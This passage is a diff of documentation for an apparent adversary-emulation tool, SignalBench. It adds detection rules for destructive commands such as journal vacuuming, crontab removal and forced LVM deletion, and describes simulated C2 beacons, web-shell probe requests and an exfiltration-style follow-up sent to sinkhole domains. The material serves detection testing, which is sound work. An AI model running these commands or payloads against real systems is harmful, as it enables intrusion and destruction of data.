+Detection opportunities:
+
+| Signal cluster | Signal | Rule anchor |
+|---|---|---|
+| Journal wipe | `journalctl --rotate` subprocess | `actor_process_image_name="journalctl" AND cmdline contains "--rotate"` |
+| Journal wipe | `journalctl --vacuum-time=1s` subprocess | `actor_process_image_name="journalctl" AND cmdline contains "--vacuum-time"` |
+| Crontab removal | `crontab -r` subprocess | `actor_process_image_name="crontab" AND cmdline contains "-r"` |
+| Service disable | `systemctl disable <backup-service>` subprocess | `actor_process_image_name="systemctl" AND cmdline contains "disable"` AND service in backup list |
+| LVM enumeration | `vgdisplay`, `lvdisplay` subprocess | `process_name IN ("vgdisplay","lvdisplay")` from non-root management process |
+| LVM delete | `lvremove --force` subprocess | `process_name="lvremove" AND cmdline contains "--force"` |
+| VG delete | `vgremove --force` subprocess | `process_name="vgremove" AND cmdline contains "--force"` |
+| Marker file | `backup_deleted.log` created in `/tmp` | `file_name="backup_deleted.log" AND file_path ~= "^/tmp/"` |
+
+**XQL detection skeleton (Cortex XSIAM):**
+
+```xql
+// Rule 1: Journal wipe sequence
+dataset = xdr_data
+| filter event_type = PROCESS and
+  action_process_image_name = "journalctl" and
+  (
+    causality_actor_process_command_line contains "--vacuum-time" or
+    causality_actor_process_command_line contains "--rotate"
+  )
+| comp count() as journal_ops by actor_process_instance_id, bin(_time, 60s)
+| filter journal_ops >= 1
+
+// Rule 2: Crontab removal
+dataset = xdr_data
+| filter event_type = PROCESS and
+  action_process_image_name = "crontab" and
+  causality_actor_process_command_line contains "-r"
+
+// Rule 3: Backup service disable sequence
+dataset = xdr_data
+| filter event_type = PROCESS and
+  action_process_image_name = "systemctl" and
+  causality_actor_process_command_line contains "disable" and
+  (
+    causality_actor_process_command_line contains "rsync" or
+    causality_actor_process_command_line contains "bacula" or
+    causality_actor_process_command_line contains "veeam" or
+    causality_actor_process_command_line contains "duplicati"
+  )
+| comp count() as disables by actor_process_instance_id, bin(_time, 30s)
+| filter disables >= 2
+
+// Rule 4: LVM snapshot deletion cluster
+dataset = xdr_data
+| filter event_type = PROCESS and
+  (
+    (action_process_image_name = "lvremove" and
+     causality_actor_process_command_line contains "--force") or
+    (action_process_image_name = "vgremove" and
+     causality_actor_process_command_line contains "--force") or
+    action_process_image_name in ("vgdisplay", "lvdisplay")
+  )
+
+// Rule 5: T1490 marker file in /tmp
+dataset = xdr_data
+| filter event_type = FILE and
+  file_name = "backup_deleted.log" and
+  file_path ~= "^/tmp/"
+```
+
+Cleanup:
+- All five phases use synthetic targets (journal `--directory`, crontab `-u`,
+  systemctl synthetic units, LVM synthetic paths) so no real system state
+  was modified.  Cleanup is a single `remove_dir_all` on the session scratch
+  directory, removing the session log and the marker file.
+- Cleanup runs automatically after each technique execution.  Pass
+  `--no-cleanup` to retain artefacts for inspection (safe, because no real
+  state was modified — the crontab is never touched).
 
 ## SOFTWARE Simulations
 
@@ -2326,7 +2601,7 @@ PACEMAKER is a credential-stealing malware documented in Mandiant's April 19, 20
 The malware specifically targets authentication realms used by Pulse Secure VPN including LDAP, RADIUS, and ACE authentication systems, extracting usernames, passwords, and authentication tokens from process memory.
 
 How it works:
-1. Extracts an embedded 64-bit ELF binary to /tmp/signalbench_sim-pacemaker
+1. Extracts an embedded 64-bit ELF binary to /tmp/signalbench_sim-pacemaker_<random>/signalbench_sim-pacemaker (a private 0700 directory)
 2. The binary contains YARA signature strings matching FE_APT_Trojan_Linux_PACEMAKER rules:
    - `/proc/%d/mem` - Used to read process memory for credential extraction
    - `/proc/%s/maps` - Used to locate credential data in memory regions
@@ -2349,8 +2624,8 @@ Parameters:
 - `scan_interval`: Memory scan interval in seconds (default: 2)
 
 Artefacts:
-- /tmp/signalbench_sim-pacemaker (ELF binary with YARA signatures, cleaned up automatically)
-- /tmp/signalbench_sim-pacemaker-launcher.sh (bash launcher script, cleaned up automatically)
+- /tmp/signalbench_sim-pacemaker_<random>/signalbench_sim-pacemaker (ELF binary with YARA signatures, cleaned up automatically)
+- /tmp/signalbench_sim-pacemaker_<random>/signalbench_sim-pacemaker-launcher.sh (bash launcher script, cleaned up automatically)
 - /tmp/signalbench_sim_dsactiveuser.statementcounters (credential file, cleaned up automatically)
 - /tmp/signalbench_sim_dsstartssh.statementcounters (credential file, cleaned up automatically)
 - /tmp/signalbench_sim_dsserver-check.statementcounters (credential file, cleaned up automatically)
@@ -2366,12 +2641,12 @@ To test YARA detection:
 signalbench run S1109 --no-cleanup
 
 # Scan with YARA rules
-yara -s pacemaker_rules.yar /tmp/signalbench_sim-pacemaker
+yara -s pacemaker_rules.yar /tmp/signalbench_sim-pacemaker_*/signalbench_sim-pacemaker
 ```
 
 Detection opportunities:
 - YARA signature detection (FE_APT_Trojan_Linux_PACEMAKER rules)
-- File creation patterns in /tmp/ds*.statementcounters
+- File creation patterns: `/tmp/signalbench_sim_ds*.statementcounters` here, `/tmp/ds*.statementcounters` for the real malware
 - Execution of binaries from /tmp directory
 - Process memory access patterns (/proc/*/mem, /proc/*/maps access)
 - Suspicious process names or command-line arguments
@@ -2439,9 +2714,10 @@ How it works:
    process-spoofing primitive -- that is T1036-PROC's role).
 3. Opens the raw packet socket: `socket(AF_PACKET, SOCK_RAW, htons(ETH_P_ALL))`.
 4. Hard-binds the socket to the loopback interface via
-   `setsockopt(SO_BINDTODEVICE, "lo")`. This is the primary safety guard -- the socket
-   physically cannot see traffic from any non-loopback interface, so no real magic packet
-   can ever reach the (inert) trigger.
+   `setsockopt(SO_BINDTODEVICE, "lo")` and `bind(2)`. The bind is the primary safety guard --
+   the socket then sees no traffic of any other interface, so no real magic packet can reach
+   the (inert) trigger. (Linux does not apply SO_BINDTODEVICE to packet sockets; it is there
+   as telemetry.)
 5. Attaches a real cBPF filter program built from `build_bpfdoor_filter()`. The filter
    accepts IPv4 packets carrying the documented magic at the protocol-specific offset
    (TCP at offset 54, UDP at offset 42, ICMP 32-bit at offset 38) and drops everything else.
@@ -2460,13 +2736,14 @@ How it works:
    regardless of operator config). This is the EDR-visible "BPFDoor sitting on a raw socket"
    window.
 10. Closes the socket (which detaches the BPF filter) and writes a session log under
-    /tmp/signalbench_bpfdoor_<session>/run.log. Cleanup removes the PID file and the
+    /tmp/signalbench_bpfdoor_<random>/run.log. Cleanup removes the PID file and the
     session directory.
 
 Commands executed:
 ```
 socket(AF_PACKET, SOCK_RAW, htons(ETH_P_ALL))
-setsockopt(SO_BINDTODEVICE, "lo")                         [safety envelope]
+setsockopt(SO_BINDTODEVICE, "lo")                         [telemetry]
+bind(AF_PACKET, ifindex of lo)                            [safety envelope]
 setsockopt(SO_ATTACH_FILTER, <cBPF, magic 0x5293/0x7255/0x39393939>)
 prctl(PR_SET_NAME, "udevd")                               [or chosen masquerade]
 write       /var/run/haldrund.pid                         [or chosen pid_filename]
@@ -2488,8 +2765,8 @@ Parameters:
 Artefacts:
 - /var/run/<pid_filename> (PID file matching one of the documented BPFDoor names, removed on
   cleanup)
-- /tmp/signalbench_bpfdoor_<session>/run.log (session audit log)
-- /tmp/signalbench_bpfdoor_<session>/ (session directory, removed on cleanup)
+- /tmp/signalbench_bpfdoor_<random>/run.log (session audit log)
+- /tmp/signalbench_bpfdoor_<random>/ (session directory, removed on cleanup)
 
 **YARA / detection signatures keyed on:**
 - The cBPF filter bytecode (magic constants 0x5293, 0x7255, 0x39393939 at the documented
@@ -2503,12 +2780,12 @@ Artefacts:
   installed service.
 
 **Safety envelope (hard-coded, not operator-overridable):**
-- Raw socket is bound to the `lo` interface only via SO_BINDTODEVICE.
+- Raw socket is bound to the `lo` interface only, with bind(2).
 - Magic-packet trigger callback is provably inert: no fork, no execve, no iptables, no
   /bin/sh, no callback connection -- just a debug log line and return.
 - Listen window is hard-capped at 30 seconds.
 - `masquerade_name` and `pid_filename` are restricted to the documented BPFDoor sets.
-- No filesystem mutation outside /tmp/signalbench_bpfdoor_<session>/ and one PID file at
+- No filesystem mutation outside /tmp/signalbench_bpfdoor_<random>/ and one PID file at
   /var/run/<documented-name>.
 - No self-unlink, no timestamp manipulation, no anti-forensic side effects.
 
@@ -2588,12 +2865,13 @@ GTFOBins categories scanned (100+ binaries):
 
 How it works:
 1. Loads database of 100+ GTFOBins entries with escape methods
-2. Scans /usr/bin, /usr/sbin, /bin, /sbin, /usr/local/bin for installed binaries
+2. Scans /usr/bin, /usr/sbin, /bin, /sbin, /usr/local/bin for installed binaries. One that another user can change, or that a link another user can change leads to, is reported as such and never run
 3. Parses sudo -l -n output to identify sudo-allowed commands
 4. Detects SUID binaries via find -perm -4000 in each directory
 5. Cross-references installed binaries against GTFOBins database
 6. Reports exploitable vectors with escape commands (does NOT execute)
-7. Generates comprehensive report with severity assessment
+7. Starts each binary it can use with harmless options (`--version`, then `--help` or a command that only prints), unless `generate_telemetry=false`. `cpan` is reported and never started: it has no option that only prints
+8. Generates comprehensive report with severity assessment
 
 Commands executed:
 ```bash
@@ -2606,9 +2884,9 @@ find /usr/local/bin -perm -4000 -type f
 ```
 
 Parameters:
-- `artefact_path`: Path to save probe results (default: /tmp/signalbench_gtfobins_probe.txt)
 - `check_sudo`: Whether to check sudo permissions (default: true)
 - `check_suid`: Whether to scan for SUID binaries (default: true)
+- `generate_telemetry`: Start the binaries found with harmless options to generate telemetry (default: `true`)
 
 Artefacts:
 - GTFOBins probe results file (cleaned up automatically)
@@ -2621,14 +2899,14 @@ Detection opportunities:
 - Reading of /etc/sudoers or sudo cache
 - File creation containing escalation findings
 
-## CONTAINER ESCAPE - Advanced Breakout Techniques
+## PRIVILEGE ESCALATION - Container Escape: Advanced Breakout Techniques
 
 ### T1611-BREAKOUT - Advanced Container Breakout Vectors
 
 **Attribution:** Based on deepce, Unit42 research, LinPEAS, and CDK container exploitation toolkit
 
 Description:  
-READ-ONLY analysis of kernel-level container breakout vectors. Probes core_pattern, binfmt_misc handlers, uevent_helper, and related kernel parameters for escape potential. Uses permission checks (stat) to detect writability without modification.
+READ-ONLY analysis of kernel-level container breakout vectors. Probes core_pattern, binfmt_misc handlers, uevent_helper, and related kernel parameters for escape potential. Uses permission checks (stat, access) to detect writability without modification.
 
 How it works:
 1. Core Pattern Analysis:
@@ -2679,7 +2957,7 @@ Detection opportunities:
 - CAP_SYS_ADMIN capability checks
 - Stat calls on kernel tunable paths
 
-### T1611-CVE - Container Runtime CVE Checks
+### T1611-CVE - Runtime CVE Vulnerability Check
 
 **Attribution:** Based on LinPEAS, Traitor, and deepce vulnerability checks
 
@@ -2699,9 +2977,9 @@ How it works:
 1. Checks runc version at /usr/bin/runc, /usr/sbin/runc, /usr/local/bin/runc
 2. Parses version to detect CVE-2019-5736 vulnerable versions
 3. Checks containerd version for CVE-2020-15257
-4. Parses kernel version for Dirty Pipe and Dirty COW vulnerabilities
+4. Parses kernel version for Dirty Pipe and Dirty COW vulnerabilities. A distribution's kernel (`5.15.0-91-generic`) in the affected range is reported as [INFO], not as vulnerable: its number does not say whether the fix was backported
 5. Queries Docker daemon version
-6. Reports [VULNERABLE] or [SAFE] status for each component
+6. Reports [VULNERABLE], [SAFE] or (cannot tell) [INFO] for each component
 7. Generates comprehensive vulnerability report
 
 Commands executed:
@@ -2773,177 +3051,469 @@ Detection opportunities:
 
 ## COMMAND AND CONTROL - IOC-Based Detection
 
-### T1071-IOC - Suspicious Domain Connections (Legacy Monolithic ID)
+T1071-IOC-HTTP, -STRATUM, -ASYNCRAT and -DNS each run one part of the earlier single T1071-IOC technique, which is no longer registered. `signalbench suite c2-framework-profiling` runs them in sequence, followed by T1572-SOFTETHER. The other T1071-IOC-* techniques are the [malware check-ins](#command-and-control---malware-check-ins).
 
-> **Note:** T1071-IOC has been split into four independent techniques in v1.8.5:
-> - **T1071-IOC-HTTP** -- HTTP C2 framework beaconing (9 frameworks, Snort rule coverage)
-> - **T1071-IOC-STRATUM** -- Stratum v1 cryptocurrency mining protocol simulation
-> - **T1071-IOC-ASYNCRAT** -- AsyncRAT TLS handshake to port 8888 (CN=AsyncRAT Server)
-> - **T1071-IOC-DNS** -- Raw UDP/53 dnscat2 and Cobalt Strike DNS beacon probes + T1048-style 120-query exfil burst
->
-> **T1572-SOFTETHER** (SoftEther / PacketiX VPN Protocol Tunneling) is a companion technique added to the `c2-framework-profiling` suite in v1.8.7.
->
-> Run all five as a group: `signalbench suite c2-framework-profiling`
->
-> The documentation below describes the full combined behaviour; each sub-ID implements the corresponding phase independently.
-
-**Attribution:** Based on ttp-bench IOC patterns and threat intelligence feeds
+### T1071-IOC-HTTP - Suspicious Domain Connections - HTTP C2 Framework Profiling
 
 Description:  
-Connects to known malicious and suspicious domains across four phases to generate C2-like network telemetry. Phase 1 sends HTTP requests profiled to match nine C2 frameworks: PoshC2 (10 binary-variant POSTs with SessionID= cookie), Sliver (19-request session with IE11 User-Agent, mixing Snort-rule-targeted prefixed paths with numeric nonces and Razy-coverage un-prefixed paths with hex nonces), Cobalt Strike (6 HTTP patterns covering Snort sids 63772/65446/300048/54175/54182/56616 plus the /track Razy beacon), AdaptixC2 BEACON (4 POSTs to /uri.php and /endpoint/api with X-Beacon-Id / X-App-Id headers and size-prefixed RC4 bodies), PowerShell Empire (4-request lifecycle: /launcher stager pull, then STAGE1 / RESULT_POST / TASKING_REQUEST beacons with RoutingPacket session cookies), Mythic Apollo (3-request lifecycle: encrypted-blob checkin POST, JhY3Rpb24iOi= URI literal GET, encrypted-blob post_response POST), Havoc (3-request DEADBEEF/B16B00B5 sequence), BabyShark (nasbench /momyshark route), and standard framework probes including web shell patterns. Phase 2 runs full Stratum v1 cryptocurrency mining sessions against pool.signalbench-mining.com and stratum.signalbench-crypto.net on ports 3333 and 4444, maintaining at least 5 seconds of bidirectional dwell per connection so Palo Alto App-ID classifies each session as stratum-mining. Phase 3 opens a TLS 1.2 connection to the sinkhole on port 8888; the sinkhole presents a certificate with CN=AsyncRAT Server, triggering the AsyncRAT Snort rule on TLS handshake inspection (TLS 1.2 is required because TLS 1.3 encrypts the Certificate message). Phase 4 sends raw UDP/53 probes to the sinkhole IP: a 78-byte dnscat2 tunnel-init packet and two 27-byte Cobalt Strike DNS beacon packets (QTYPE A and TXT).
+HTTP C2 framework profiling across 20 suspicious domains via the sinkhole. Eleven of the domains carry a C2 framework profile whose requests go to the sinkhole's port 4444 with the domain in the Host header: PoshC2, Sliver, Cobalt Strike (Snort sids 63772/65446/300048/54175/54182/56616 plus the /track Razy beacon), AdaptixC2 BEACON, PowerShell Empire, Mythic, Havoc, Metasploit/Meterpreter, BabyShark, dnscat2 over HTTP and a web shell probe. The other nine are fetched once with a plain curl. Every tested domain is also looked up in DNS.
 
-Domains and IPs tested:
+Targets (in run order):
 
-| Target | Category |
-|--------|----------|
-| signalbench-c2-test.tk | Suspicious TLD (.tk) |
-| signalbench-malware.ru | Suspicious TLD (.ru) / Cobalt Strike HTTP profiles |
-| signalbench-backdoor.cn | Suspicious TLD (.cn) / PoshC2 profiles |
-| signalbench-rat.xyz | Suspicious TLD (.xyz) / Sliver HTTP profiles |
-| signalbench-payload.top | Suspicious TLD (.top) |
-| xk8f2m9p3q.t1071.signalbench.sigre.xyz | DGA-like pattern |
-| a1b2c3d4e5f6.t1071.signalbench.sigre.xyz | DGA-like pattern |
-| q9w8e7r6t5.t1071.signalbench.sigre.xyz | DGA-like pattern |
-| update.signalbench-services.com | Update masquerading |
-| cdn.signalbench-delivery.net | CDN masquerading |
-| api.signalbench-auth.io | API masquerading / BabyShark and dnscat2 HTTP profiles |
-| 192.0.2.1 | TEST-NET-1 IP (RFC 5737) |
-| 198.51.100.1 | TEST-NET-2 IP (RFC 5737) |
-| 203.0.113.1 | TEST-NET-3 IP (RFC 5737) |
-| signalbench.onion.link | Tor proxy pattern |
-| pool.signalbench-mining.com | Mining pool pattern (Stratum Phase 2) |
-| stratum.signalbench-crypto.net | Stratum protocol pattern (Stratum Phase 2) |
-| signalbench-mythic.pw | Mythic Apollo C2 pattern (.pw TLD) |
-| signalbench-havoc.cc | Havoc C2 pattern (.cc TLD) |
-| signalbench-empire.net | PowerShell Empire C2 listener (.net masquerade) |
+| Target | Reason | Framework profile |
+|--------|--------|-------------------|
+| signalbench-c2-test.tk | Suspicious TLD (.tk) | Metasploit/Meterpreter |
+| signalbench-malware.ru | Suspicious TLD (.ru) | Cobalt Strike |
+| signalbench-backdoor.cn | Suspicious TLD (.cn) | PoshC2 |
+| signalbench-rat.xyz | Suspicious TLD (.xyz) | Sliver |
+| signalbench-payload.top | Suspicious TLD (.top) | AdaptixC2 |
+| xk8f2m9p3q.t1071.signalbench.sigre.xyz | DGA-like pattern | - |
+| a1b2c3d4e5f6.t1071.signalbench.sigre.xyz | DGA-like pattern | - |
+| q9w8e7r6t5.t1071.signalbench.sigre.xyz | DGA-like pattern | - |
+| update.signalbench-services.com | Update masquerading | BabyShark |
+| cdn.signalbench-delivery.net | CDN masquerading | Web shell probe |
+| api.signalbench-auth.io | API masquerading | dnscat2 (HTTP tunnel) |
+| n7v3x8q2z1.t1071.signalbench.sigre.xyz | DGA-like pattern | - |
+| k4p9m2r7w5.t1071.signalbench.sigre.xyz | DGA-like pattern | - |
+| h6t1s4b8j3.t1071.signalbench.sigre.xyz | DGA-like pattern | - |
+| signalbench.onion.link | Tor proxy pattern | - |
+| pool.signalbench-mining.com | Mining pool pattern | - |
+| stratum.signalbench-crypto.net | Stratum protocol pattern | - |
+| signalbench-mythic.pw | Mythic C2 pattern (.pw TLD) | Mythic |
+| signalbench-havoc.cc | Havoc C2 pattern (.cc TLD) | Havoc |
+| signalbench-empire.net | PowerShell Empire C2 listener (.net masquerade) | PowerShell Empire |
 
-Domain classification:
+How it works:
+1. Resolves the sinkhole IP from `sinkhole.signalbench.sigre.xyz` through the system resolver (fallback `198.135.184.22`, on which the framework requests are logged as sent rather than answered)
+2. As root: appends a block between `# SIGNALBENCH-T1071-IOC-START` and `# SIGNALBENCH-T1071-IOC-END` to /etc/hosts mapping the 14 domains outside `*.sigre.xyz` to the sinkhole IP (written to a new `/etc/.hosts.signalbench.<random>`, then renamed over /etc/hosts, whose mode, owner, SELinux label and ACL are kept); a block already present is left as it is. Where /etc/hosts cannot be replaced, as in a container, the run goes on without the block
+3. Not root: one of those 14 domains is tested only if `getent hosts <domain>` returns the sinkhole IP; the rest are skipped and listed at the end with the /etc/hosts lines that would enable them. /etc/hosts is not changed
+4. Sends each framework profile's requests to `http://<sinkhole>:4444` with `Host: <domain>`:
+   - PoshC2 (signalbench-backdoor.cn): 10 POSTs to `/news.php`, each with `Cookie: SessionID=<base64url of the variant's first 16 bytes>`, `X-Requested-With: XMLHttpRequest`, `Content-Type: application/octet-stream` and a 1500-byte body (a 20-byte JPEG JFIF header, the 40-byte variant from `POSHC2_VARIANTS`, random fill); then a TLS 1.2 handshake to the sinkhole's port 443 with SNI `signalbench-backdoor.cn` (`openssl s_client -tls1_2 -brief`), labelled in the output as the PoshC2 certificate (CN=P18055077)
+   - Sliver (signalbench-rat.xyz): 19 requests with the User-Agent `Mozilla/5.0 (Windows NT 10.0; WOW64; Trident/7.0; rv:11.0) like Gecko` and `Accept-Language: en-US`, every URI ending `?_=<nonce>`: 8 at the paths of Snort sids 57675-57682 (`/static/robots.txt`, `/wordpress/login.php`, ...) and 3 framework variants (`/fonts/glyphicons.woff`, `/static/keys.html`, `/img/spacer.png`) with a numeric nonce, then 8 Razy-coverage requests at un-prefixed paths (`/robots.txt`, `/wp/in.php`, `/api.php`, ...) with a 16-hex nonce. Some carry `Cookie: PHPSESSID=<32 hex>`; none carries a body
+   - Cobalt Strike (signalbench-malware.ru): GET `/get` with `Cookie: auth_tokenAB01=ABCDEFGHIJKLMNOPQRSTUVWXYZABCDEF`; GET `/oscp/beacon` with a Chrome/88 User-Agent and no Accept-Encoding or Accept-Language header; POST `/submit.php?id=1` with an 8-byte body (a 4-byte little-endian length, then `AAAA`); GET `/mPlayer`; GET then POST `/compatible?id=<uuid>`, the POST's body `data=<base64 of the uuid>&from=0`; POST `/track` with a JSON body carrying `locale`, `channel`, `addon`, `cli` and `l-monitor` keys
+   - Havoc (signalbench-havoc.cc): GET `/js/jquery-3.6.4.min.js?id=<8 hex>&hash=<8 hex>` with a `Server: Apache` request header; POST `/Collectors/3.0/settings/mail/` with a 16-byte body carrying `DE AD BE EF` at bytes 4-7 and `00 00 00 20` at bytes 8-11; POST `/Collectors/3.0/events/mail/` with `B1 6B 00 B5` at bytes 4-7
+   - Web shell probe (cdn.signalbench-delivery.net): GET `/uploads/files/shell.php?cmd=id`; GET `/wp-content/plugins/backup/shell.php` with base64 `z0`, `z1` and `z2` parameters; GET `/app/webroot/files/update.aspx?codes=base64&clazz=SolarWinds.Orion&method=TestMethod&args=whoami`; POST `/cgi-bin/php.cgi` with the form body `cmd=id&passwd=../../../etc/passwd`
+   - The other six send one request to port 4444 and, where the profile has one, a follow-up to the sinkhole's port 80:
+     - Metasploit/Meterpreter (signalbench-c2-test.tk): POST `/aFzBt` with the body `RECV`, `Cookie: TotallySafeC2=AAAAAAAAAAAAAAAA` and the User-Agent `Mozilla/4.0 (compatible; MSIE 6.1; Windows NT)`; follow-up GET `/dEpOq`
+     - AdaptixC2 (signalbench-payload.top): POST `/uri.php` with `X-Beacon-Id: <16 hex>`, the Firefox 20 User-Agent `Mozilla/5.0 (Windows NT 6.2; rv:20.0) Gecko/20121202 Firefox/20.0` and a body shaped as BEACON's `[4-byte LE size][RC4 ciphertext][16-byte RC4 key]` (size 96, random bytes); follow-up POST `/endpoint/api` with `X-App-Id` and the same body
+     - PowerShell Empire (signalbench-empire.net): GET `/admin/get.php` with `Cookie: session=<base64 of a RoutingPacket-shaped 44 bytes: 12-byte nonce, 32-byte block>` and the User-Agent `Mozilla/5.0 (Windows NT 6.1; WOW64; Trident/7.0; rv:11.0) like Gecko`; follow-up POST `/login/process.php` with the same cookie and an empty body
+     - BabyShark (update.signalbench-services.com): GET `/momyshark?key=b4bysh4rk` with a Chrome/70 User-Agent; the follow-up repeats it with the result in the User-Agent, `<User-Agent> | L2hvbWUvdXNlcgo= | 1`
+     - dnscat2 (api.signalbench-auth.io): POST `/api/auth/validate` with the User-Agent `Go-http-client/1.1`, `X-Session-ID: <uuid>`, `X-Packet-Index: 0` and 16 bytes of `0x01`; follow-up with `X-Packet-Index: 1` and 16 bytes of `0x02`
+     - Mythic (signalbench-mythic.pw): GET `/api/v1/agent?JhY3Rpb24iOi=<base64 of a uuid and {"action":"get_tasking",...}>` with `Cookie: aC2token=<32 hex>` and a Chrome/120 User-Agent; no follow-up
+5. Pauses 2 seconds after the PoshC2, Sliver, Cobalt Strike and Havoc sequences
+6. Fetches each domain without a profile once (`curl http://<domain>`), the three outside `*.sigre.xyz` pinned to the sinkhole IP with `--resolve`. No request of this technique uses a proxy (`--noproxy '*'`): a proxy would resolve the names itself
+7. Looks every tested domain up with dig (the native resolver when dig is absent)
+8. Logs each outcome and prints a summary: connections, ok, failed, skipped. The run is `FAILED` when no connection got an answer, except where the sinkhole's name does not resolve: then the requests go to the fallback address, no answer is expected, and it is `EXECUTED`
 
-Domains are split into two categories. Safe domains are always tested without prerequisites. Unowned domains require /etc/hosts configuration or root privileges to add it automatically.
-
-- Safe: *.sigre.xyz (GoCortex-owned; DNS resolves without host entries)
-- Safe: TEST-NET IP addresses 192.0.2.1, 198.51.100.1, 203.0.113.1 (RFC 5737)
-- Unowned: signalbench-c2-test.tk, signalbench-malware.ru, signalbench-backdoor.cn, signalbench-rat.xyz, signalbench-payload.top, signalbench-empire.net, update.signalbench-services.com, cdn.signalbench-delivery.net, api.signalbench-auth.io, signalbench.onion.link, pool.signalbench-mining.com, stratum.signalbench-crypto.net, signalbench-mythic.pw, signalbench-havoc.cc
-
-How it works (root mode):
-
-1. Detects root privileges via geteuid()
-2. Reads /etc/hosts and checks for an existing SIGNALBENCH-T1071-IOC-START marker
-3. If not present, resolves the sinkhole IP from `sinkhole.signalbench.sigre.xyz` (fallback `203.0.113.1`) then builds a marker block mapping all 14 unowned domains to that IP
-4. Writes the block atomically: writes to /etc/.hosts.signalbench.{pid}, then renames over /etc/hosts
-5. Creates /tmp/.signalbench_t1071_hosts_modified to record that the file was changed
-6. Tests all 19 targets via curl and dig
-7. On cleanup, reads /etc/hosts and verifies both START and END markers are present
-8. If one marker is missing (malformed block), cleanup aborts and prints a manual intervention warning
-9. If both markers are present, strips the marker block atomically and removes the marker file
-
-How it works (non-root mode):
-
-1. For each unowned domain, calls getent hosts to check whether it resolves to the runtime-resolved sinkhole IP (from `sinkhole.signalbench.sigre.xyz`, fallback `203.0.113.1`)
-2. Domains that do not resolve to that IP are skipped; a [WARN] block lists them with manual /etc/hosts instructions
-3. Safe domains and any unowned domains already present in /etc/hosts are tested normally
-4. /etc/hosts is not modified; no marker file is created
-
-Common steps (both modes):
-
-1. Displays target table to console before testing
-2. For each tested target, attempts HTTP connection via curl to generate network telemetry
-3. Performs DNS lookup via dig for additional telemetry
-4. Logs results per target: HTTP code, timing, resolved IP, DNS response
-5. Prints per-target [OK] / [--] / [FAIL] / [WARN] status to console
-6. Prints summary on completion: attempted, successful, failed, skipped
-
-Commands executed (Phase 1):
+Commands executed:
 ```bash
 getent hosts {domain}
-curl -s -o /dev/null -w "%{http_code},%{time_total},%{remote_ip}" --max-time 3 --connect-timeout 3 http://{target}
-dig +short +time=1 +tries=1 {target}
+curl --noproxy '*' -s -o /dev/null -w "%{http_code},%{time_total},%{remote_ip}" --max-time {timeout} --connect-timeout {timeout} [--resolve {domain}:80:{sinkhole_ip}] http://{domain}
+dig +short +time=1 +tries=1 {domain}
+openssl s_client -connect <sinkhole_ip>:443 -tls1_2 -brief -servername signalbench-backdoor.cn </dev/null
 ```
-
-Phase 1 also dispatches framework-specific request sequences for each of the nine C2 profiles:
-
-- PoshC2: 10 POST requests to /news.php with `Cookie: SessionID=<base64url(variant[:16])>` and `Content-Type: application/octet-stream`; 40-byte binary bodies from the POSHC2_VARIANTS constant
-- Sliver: 19 requests to signalbench-rat.xyz using `Mozilla/5.0 (Windows NT 10.0; WOW64; Trident/7.0; rv:11.0) like Gecko` User-Agent and `Accept-Language: en-US`.  Split into three sub-sets: (a) 8 requests targeting Snort sids 57675-57682 with prefixed paths (e.g. `/static/robots.txt`, `/wordpress/login.php`) and numeric `?_=[0-9]{1,9}` nonces; (b) 3 framework-extension variants (.woff stager, .html key exchange, .png close session); (c) 8 Razy-coverage requests with the un-prefixed pre-Plan-D URI set (`/robots.txt`, `/wp/in.php`, `/api.php`, etc.) and hex `?_=<16hex>` nonces.  All POSTs carry no Content-Type and no body
-- Cobalt Strike: GET /get with `Cookie: auth_tokenAB01=<32 uppercase chars>`; GET /oscp/beacon with Chrome/88 UA and no Accept-Encoding; POST /submit.php?id=1 with 4-byte LE length prefix and binary body; GET /mPlayer; GET then POST /compatible?id=<uuid> with `data=<b64>&from=0` body; POST /track with `{"locale":"en","channel":"prod","addon":"<uuid>","cli":"<val>","l-<val>":"<val>"}` body (the `/track` JSON also fires the PAN Razy C2 sig)
-- AdaptixC2 BEACON: 4 POSTs to signalbench-payload.top (default `/uri.php` with `X-Beacon-Id` header + Firefox 20 UA + `Mozilla/5.0 (Windows NT 6.2; rv:20.0) Gecko/20121202 Firefox/20.0`; observed `/endpoint/api` with `X-App-Id` header + Chrome 121 UA), body `[4-byte LE size][N-byte RC4 ciphertext][16-byte RC4 key]`
-- Empire: 4-request lifecycle to signalbench-empire.net with IE11 Trident/7.0 UA: GET /launcher (stager), GET /admin/get.php (STAGE1), POST /login/process.php (RESULT_POST), GET /news.php (TASKING_REQUEST).  Session cookie value is base64 of Empire 5 RoutingPacket: 12-byte nonce + 32-byte ChaCha20-Poly1305 block + optional encData
-- Mythic Apollo: 3-request lifecycle to signalbench-mythic.pw with `Mozilla/5.0 (Windows NT 6.3; Trident/7.0; rv:11.0) like Gecko` UA: POST /data checkin (body = base64(UUID + IV(16) + ciphertext(240) + HMAC-SHA256(32))); GET /index?q=JhY3Rpb24iOi=<base64(uuid+plaintext-JSON)> for the Snort sid:63316 URI literal match; POST /data post_response (encrypted-blob shape)
-- Havoc: GET `/js/jquery-3.6.4.min.js?id=<rand>&hash=<rand>` with `Server: Apache` request header; POST `/Collectors/3.0/settings/mail/` with `DE AD BE EF` at bytes 4-7 and `00 00 00 20` at bytes 8-11; POST `/<rand>` with `B1 6B 00 B5` at bytes 4-7
-- BabyShark: GET `/momyshark?key=b4bysh4rk` with `Chrome/70.0.3538.77` User-Agent; follow-up POST with pipe-delimited exfil payload to api.signalbench-auth.io
-- dnscat2 HTTP tunnel: POST requests to api.signalbench-auth.io with `Go-http-client/1.1` User-Agent and `X-Session-ID` header
-
-A 2-second sleep is applied after each multi-request sequence to allow the PA-440 to age out each session before the next profile begins.
-
-Confirmed PAN PA-440 detections from this profile set: Cobalt Strike Beacon C2, Razy C2,
-AdaptixC2 C2, Havoc Framework C2, AsyncRAT C2, Generic Cryptominer, CobaltStrike.Gen DNS.
-Sliver, Mythic Apollo, and Empire PAN signatures appear to require HTTPS layer presence
-and Go/C#-specific JA3 fingerprints; they do not fire on plain HTTP traffic generated
-from Python stdlib or the Rust binary's plain-HTTP path.
-
-Phase 2: Stratum Protocol Simulation
-
-After Phase 1 completes, the technique opens direct TCP connections to pool.signalbench-mining.com and stratum.signalbench-crypto.net on ports 3333 and 4444. Each connection runs a full Stratum v1 exchange that generates bidirectional JSON-RPC traffic for at least 5 seconds.
-
-Exchange sequence per connection:
-
-1. Client sends mining.subscribe; server responds with subscribe result, mining.set_difficulty, and mining.notify (job sb00); client extracts job_id from the notify
-2. Client sends mining.authorize; server responds with authorize result, updated mining.set_difficulty, mining.notify (job sb01), and a client.get_version request; client sends client.get_version response
-3. Four submit rounds, each ~1 second apart:
